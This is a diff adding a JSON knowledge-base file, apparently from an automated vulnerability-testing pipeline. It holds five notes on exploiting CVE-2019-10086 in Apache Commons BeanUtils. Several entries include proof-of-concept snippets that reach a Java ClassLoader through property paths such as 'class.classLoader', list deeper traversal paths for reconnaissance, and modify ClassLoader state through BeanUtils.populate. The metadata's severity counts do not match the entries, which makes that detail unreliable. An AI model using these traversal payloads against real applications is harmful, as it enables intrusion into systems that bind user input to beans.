@@ -1,0 +1,91 @@
+{
+  "framework": "Apache Commons BeanUtils",
+  "package": "commons-beanutils:commons-beanutils",
+  "learning_version": "1.0.0",
+  "last_updated": "2026-02-06T21:30:00Z",
+  "cves_analyzed": [
+    "CVE-2019-10086"
+  ],
+  "learnings": [
+    {
+      "learning_id": "cb_001",
+      "category": "exploit_development",
+      "title": "BeanUtils ClassLoader Access: Use PropertyUtils.getProperty",
+      "description": "CVE-2019-10086 is trivially exploitable by passing 'class.classLoader' as a property path to PropertyUtils.getProperty(). Returns the actual ClassLoader object reference.",
+      "problem": "Understanding the simplest exploitation path for class property traversal",
+      "solution": "PropertyUtils.getProperty(anyBean, 'class.classLoader') returns the ClassLoader. No special setup needed - works on any Java object because getClass() is defined on Object.",
+      "code_example": "Object bean = new Date();\nObject loader = PropertyUtils.getProperty(bean, \"class.classLoader\");\n// loader = jdk.internal.loader.ClassLoaders$AppClassLoader@41005828\n// Can now load arbitrary classes: ((ClassLoader)loader).loadClass(\"java.lang.Runtime\")",
+      "severity": "critical",
+      "applicable_versions": ["1.9.2", "1.9.3"],
+      "related_cves": ["CVE-2019-10086", "CVE-2014-0114"],
+      "tags": ["classloader", "property-traversal", "exploitation", "trivial"]
+    },
+    {
+      "learning_id": "cb_002",
+      "category": "vulnerability_classification",
+      "title": "BeanUtils CVE-2019-10086 is APPLICATION_LEVEL",
+      "description": "ClassLoader access via property traversal is APPLICATION_LEVEL because it exploits application property binding, not protocol or framework internals.",
+      "problem": "Uncertain whether ClassLoader manipulation is APPLICATION or FRAMEWORK_INTERNAL level",
+      "solution": "Classify as APPLICATION_LEVEL because: (1) Exploited via user input to property accessor, (2) Standard HTTP endpoint exploitation, (3) Requires application to use BeanUtils with user-controlled paths",
+      "applicable_versions": ["All vulnerable versions"],
+      "related_cves": ["CVE-2019-10086"],
+      "tags": ["classification", "application-level", "property-binding"]
+    },
+    {
+      "learning_id": "cb_003",
+      "category": "exploit_development",
+      "title": "Deep Property Traversal: class.classLoader.parent and class.protectionDomain",
+      "description": "Beyond class.classLoader, deep traversal paths like class.classLoader.parent and class.protectionDomain disclose significant security information.",
+      "problem": "Exploit initially only tested basic class.classLoader access",
+      "solution": "Test multiple deep traversal paths: class.classLoader.parent (parent ClassLoader), class.protectionDomain (security permissions, code source), class.name (class identity). ProtectionDomain especially useful for recon.",
+      "code_example": "// Deep traversal paths to test:\n\"class.classLoader\"            // Main ClassLoader\n\"class.classLoader.parent\"     // Parent ClassLoader\n\"class.protectionDomain\"       // Security domain (permissions, code source)\n\"class.name\"                   // Fully qualified class name\n\"class.classLoader.defaultAssertionStatus\"  // Modifiable boolean",
+      "severity": "high",
+      "applicable_versions": ["1.9.2", "1.9.3"],
+      "related_cves": ["CVE-2019-10086"],
+      "tags": ["deep-traversal", "information-disclosure", "recon", "exploitation"]
+    },
+    {
+      "learning_id": "cb_004",
+      "category": "exploit_development",
+      "title": "BeanUtils.populate Simulates Struts 1.x Attack Pattern",
+      "description": "BeanUtils.populate() with class.classLoader.* keys simulates the real-world CVE-2014-0114 Struts 1.x attack where HTTP form parameters traverse to ClassLoader.",
+      "problem": "Needed to demonstrate realistic attack scenario beyond simple getProperty",
+      "solution": "Use BeanUtils.populate(bean, map) with keys like 'class.classLoader.defaultAssertionStatus'. This mirrors Struts 1.x ActionForm population where HTTP POST params become bean properties.",
+      "code_example": "Map<String, String> props = new HashMap<>();\nprops.put(\"name\", \"attacker\");\nprops.put(\"class.classLoader.defaultAssertionStatus\", \"true\");\nBeanUtils.populate(bean, props);  // ClassLoader property modified!",
+      "severity": "critical",
+      "applicable_versions": ["1.9.2", "1.9.3"],
+      "related_cves": ["CVE-2019-10086", "CVE-2014-0114"],
+      "tags": ["struts", "populate", "form-binding", "classloader-manipulation"]
+    },
+    {
+      "learning_id": "cb_005",
+      "category": "code_generation",
+      "title": "Spring Boot + BeanUtils: Use Spring Boot 2.3.x with Java 11",
+      "description": "For testing CVE-2019-10086, Spring Boot 2.3.x provides a simple web application framework. commons-beanutils 1.9.3 has no conflicts with Spring Boot 2.3.x.",
+      "problem": "Need a web framework to expose BeanUtils property access via HTTP endpoints",
+      "solution": "Use Spring Boot 2.3.9.RELEASE with spring-boot-starter-web. Add commons-beanutils:1.9.3 as a dependency. PropertyUtils/BeanUtils API is standalone with no conflicts.",
+      "severity": "low",
+      "applicable_versions": ["1.9.3 with Spring Boot 2.3.x"],
+      "related_cves": ["CVE-2019-10086"],
+      "tags": ["spring-boot", "dependency-management", "setup"]
+    }
+  ],
+  "metadata": {
+    "total_learnings": 5,
+    "categories_covered": [
+      "exploit_development",
+      "vulnerability_classification",
+      "code_generation"
+    ],
+    "frameworks": [
+      "Apache Commons BeanUtils"
+    ],
+    "severity_distribution": {
+      "critical": 2,
+      "high": 2,
+      "low": 1
+    },
+    "testing_methodology": "Manual vulnerability testing following FORGE methodology",
+    "validation_approach": "Container-based validation with exploit scripts and scoring"
+  }
+}
